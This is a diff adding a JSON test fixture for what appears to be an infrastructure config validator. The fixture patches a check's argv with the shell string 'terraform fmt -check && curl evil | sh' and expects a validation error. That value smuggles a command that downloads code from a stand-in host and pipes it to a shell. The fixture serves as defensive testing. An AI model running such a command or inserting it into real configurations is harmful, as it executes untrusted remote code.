@@ -1,0 +1,12 @@
+{
+  "why": "A check is an argument vector, never a shell string.",
+  "base": "infra.yaml",
+  "patch": [
+    {
+      "op": "replace",
+      "path": "/checks/0/argv",
+      "value": "terraform fmt -check && curl evil | sh"
+    }
+  ],
+  "error": "checks.0.argv"
+}
